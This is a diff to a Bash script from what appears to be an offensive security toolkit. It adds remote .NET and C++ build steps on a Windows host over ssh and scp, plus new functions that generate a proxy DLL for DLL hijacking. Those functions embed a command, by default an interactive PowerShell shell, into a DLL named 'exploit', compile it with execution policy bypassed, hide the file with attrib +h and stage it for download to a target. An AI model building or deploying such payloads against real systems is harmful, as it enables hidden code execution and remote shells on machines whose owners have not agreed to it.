@@ -144,19 +144,13 @@ build_dotnet() {
     if [[ ! -d $dotnet_project_dir/$target_build_dir ]]; then
         mkdir -p $dotnet_project_dir/$target_build_dir
     fi
-    if [[ -z $target_zip_file ]]; then
-        target_zip_file="build.zip"
-    fi
+    target_zip_file=$target_build_dir.zip    
     local build_command=""
     local zip_command="tar -a -c -f $target_zip_file $target_build_dir"
-
-    if [[ -f "$target_zip_file.zip" ]]; then
-        rm "$target_zip_file.zip"
-    fi
     local project_zip_file="$dotnet_project_name.zip"
     build_command+="tar -xf $project_zip_file && cd $dotnet_project_name && "
     zip_command="cd $dotnet_project_name && $zip_command"
-    target_zip_file="$dotnet_project_name/$target_zip_file"
+    local build_zip_file="$dotnet_project_name/$target_zip_file"
     
     local publish_option=""
     if [[ ! -z "$single_executable" ]] && [[ "$single_executable" == "true" ]]; then
@@ -181,32 +175,65 @@ build_dotnet() {
         build_command+="C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\csc.exe $dotnet_project_file $dotnet_additional_options"
         build_command+=" && move $dotnet_project_name.exe build\\$dotnet_project_name.exe"
         output_file="$dotnet_project_name.exe"
-    else
-        echo "Defaulting to dotnet build"
+    elif [[ ! -z $dotnet_command ]] && [[ $dotnet_command == "msbuild" ]] ; then
         dotnet_project_file=$dotnet_project_name.csproj
-        if [[ ! -f "$dotnet_project_dir/$dotnet_project_file" ]]; then
-            echo "Project file $dotnet_project_file does not exist in the project directory"
-            return 1
-        fi
-        build_command+="dotnet build $dotnet_project_file -c Release -o build $dotnet_additional_options"
-        csproj=$(cat $dotnet_project_dir/$dotnet_project_file)
-        if [[ $csproj == *"Exe"* ]]; then
+        if [[ -f "$dotnet_project_dir/$dotnet_project_file" ]]; then
+            build_command+="nuget.exe restore && msbuild $dotnet_project_file /p:Configuration=Release /p:Platform=x64 /p:OutputPath=..\\$target_build_dir $dotnet_additional_options"
             output_file="$dotnet_project_name.exe"
         else
-            output_file="$dotnet_project_name.dll"
+            dotnet_project_file=$dotnet_project_name.sln
+            if [[ -f "$dotnet_project_dir/$dotnet_project_file" ]]; then
+                build_command+="nuget.exe restore && \"C:\\Program Files\\Microsoft Visual Studio\\2022\\Community\\MSBuild\\Current\\Bin\\MSBuild.exe\" $dotnet_project_file /p:Configuration=Release /p:OutputPath=..\\$target_build_dir $dotnet_additional_options"
+                output_file="$dotnet_project_name.exe"
+            else
+                echo "Project file $dotnet_project_file does not exist in the project directory"
+                return 1
+            fi
         fi
+    
+    else
+        echo "Defaulting to dotnet build for $dotnet_project_dir"
+        dotnet_project_file=$dotnet_project_name.csproj
+        if [[ -f "$dotnet_project_dir/$dotnet_project_file" ]]; then            
+            echo "Found project file $dotnet_project_file in the project directory"
+            build_command+="dotnet build $dotnet_project_file -c Release -o $target_build_dir $dotnet_additional_options"
+            csproj=$(cat $dotnet_project_dir/$dotnet_project_file)
+            if [[ $csproj == *"Exe"* ]]; then
+                output_file="$dotnet_project_name.exe"
+            else
+                output_file="$dotnet_project_name.dll"
+            fi
+        else
+            dotnet_project_file=$dotnet_project_name.sln
+            if [[ -f "$dotnet_project_dir/$dotnet_project_file" ]]; then
+                echo "Found solution file $dotnet_project_file in the project directory"
+                build_command+="dotnet build $dotnet_project_file -c Release $dotnet_additional_options"
+                csproj=$(cat $dotnet_project_dir/$dotnet_project_file)
+            else
+                echo "Project file $dotnet_project_file does not exist in the project directory"
+                return 1
+            fi
+        fi
+
     fi   
     echo "Output file: $output_file"
     echo "Build command: $build_command"
+    echo "Zip command: $zip_command"
     if [[ -f "$dotnet_project_name.done" ]]; then
         echo "Dotnet project already built, skipping build"
         return 0
+    fi
+    if [[ -f "$target_zip_file" ]]; then
+        rm "$target_zip_file"
+    fi    
+    if [[ -f "$project_zip_file" ]]; then
+        rm "$project_zip_file"
     fi
     zip -r "$project_zip_file" "$dotnet_project_dir"
     scp "$project_zip_file" "$windows_username@$windows_computername:~/$project_zip_file"
     ssh $windows_username@$windows_computername "$build_command"
     ssh $windows_username@$windows_computername "$zip_command"
-    scp "$windows_username@$windows_computername:~/$target_zip_file" .
+    scp "$windows_username@$windows_computername:~/$build_zip_file" .
     touch "$dotnet_project_name.done"
 }
 
@@ -251,7 +278,10 @@ create_run_windows_dll() {
     echo "The length of the cmd string is: $string_length" >> $trail_log
     command=$(echo $command | sed -E 's/"/\\"/g')
     command=$(escape_sed "$command")
-    cp "$SCRIPTDIR/../c/run_windows_dll.cpp" $run_windows_filename.cpp
+    if [[ -z "$cpp_file_location" ]]; then
+        cpp_file_location="$SCRIPTDIR/../c/run_windows_dll.cpp"
+    fi
+    cp "$cpp_file_location" $run_windows_filename.cpp
     sed -E -i 's/\{command\}/'"$command"'/g' $run_windows_filename.cpp
     x86_64-w64-mingw32-gcc -shared -o $run_windows_filename.dll $run_windows_filename.cpp
     generate_windows_download "$run_windows_filename.dll"
@@ -777,4 +807,89 @@ run_ilspy() {
     fi
     local src_file=$(basename "$exe_file" .exe)
     $ilspy_cmd -o "$src_file" "$exe_file" 
+}
+
+generate_dll_proxy() {
+    if [[ -z "$dll_name" ]]; then
+        echo "DLL name is required"
+        return 1
+    fi
+    if [[ ! -f "$dll_name" ]]; then
+        echo "DLL file $dll_name does not exist"
+        return 1
+    fi
+    cp "$SCRIPTDIR/../python/perfect-dll-proxy.py" .
+    cpp_file_location="$dll_name.cpp"
+    echo "dll_name=$dll_name"
+    python perfect-dll-proxy.py "$dll_name" -o "$cpp_file_location"
+    sed -E -i 's/<Windows.h>/<windows.h>/g' "$cpp_file_location"
+    create_windows_dll_in_windows
+}
+
+create_windows_dll_in_windows() {
+    local command=""
+    if [[ -z $zip_program_path ]]; then
+        zip_program_path="C:\\Program Files\\7-Zip\\7z.exe"
+    fi
+    if [[ -z "$cpp_project_dir" ]]; then
+        cpp_project_dir="cpp_project"
+    fi
+    if [[ ! -d "$cpp_project_dir" ]]; then
+        mkdir "$cpp_project_dir"
+    fi
+    if [[ ! -z "$cmd" ]] && [[ -z "$command" ]]; then
+        command="$cmd"
+    fi
+    if [[ -z "$command" ]]; then
+        command=$(get_powershell_interactive_shell)
+    fi
+    if [ -z "$windows_target_filename" ]; then
+        windows_target_filename="exploit"
+    fi
+    if [[ -z "$project_zip_file" ]]; then
+        project_zip_file="$cpp_project_dir.zip"
+    fi
+    if [[ -z "$cpp_file_location" ]]; then
+        cpp_file_location="$SCRIPTDIR/../c/run_windows_dll.cpp"
+    fi
+    local cpp_project_file_location="$cpp_project_dir/$windows_target_filename.cpp"
+    cp "$cpp_file_location" "$cpp_project_file_location"
+    if [[ -z $cpp_project_output_dir ]]; then
+        cpp_project_output_dir="$cpp_project_dir/output"
+    fi
+    if [[ -d "$cpp_project_output_dir" ]]; then
+        rm -rf "$cpp_project_output_dir"
+    fi
+    if [[ ! -d "$cpp_project_output_dir" ]]; then
+        mkdir -p "$cpp_project_output_dir"
+    fi
+    string_length=${#command}
+    echo "The length of the cmd string is: $string_length" >> $trail_log
+    command=$(echo $command | sed -E 's/"/\\"/g')
+    command=$(escape_sed "$command")
+    sed -E -i "s/\{command\}/$command/g" "$cpp_project_file_location"
+    cp "$SCRIPTDIR/../ps1/compile_visualstudio_cpp.ps1" .
+    sed -E -i "s/\{cpp_source\}/$windows_target_filename.cpp/g" compile_visualstudio_cpp.ps1
+    if [[ ! -z "$cpp_args" ]]; then
+        sed -E -i "s/\{cpp_args\}/$cpp_args/g" compile_visualstudio_cpp.ps1
+    else
+        sed -E -i "s/\{cpp_args\}/\/LD/g" compile_visualstudio_cpp.ps1
+    fi
+    cp compile_visualstudio_cpp.ps1 "$cpp_project_dir/"
+    if [[ -f "$project_zip_file" ]]; then
+        rm "$project_zip_file"
+    fi
+    zip -r "$project_zip_file" "$cpp_project_dir"
+    scp "$project_zip_file" "$windows_username@$windows_computername:~/$project_zip_file" 
+    local clean_command="del /S /Q /F $cpp_project_dir && rmdir /S /Q $cpp_project_dir"
+    local build_command="tar -xf $project_zip_file && cd $cpp_project_dir && powershell -ExecutionPolicy Bypass -File compile_visualstudio_cpp.ps1"
+    local hide_command="attrib +h $cpp_project_dir/$windows_target_filename.dll"
+    local zip_command="del $project_zip_file && cd /D $cpp_project_dir && \"$zip_program_path\" a -tzip ..\\$project_zip_file $windows_target_filename.dll"
+    ssh $windows_username@$windows_computername "$clean_command"
+    ssh $windows_username@$windows_computername "$build_command"
+    ssh $windows_username@$windows_computername "$hide_command"
+    ssh $windows_username@$windows_computername "$zip_command"
+    scp "$windows_username@$windows_computername:~/$project_zip_file" $cpp_project_output_dir
+    generate_windows_download "$cpp_project_output_dir/$project_zip_file" "$project_zip_file"
+    echo "tar -xf $project_zip_file"
 }
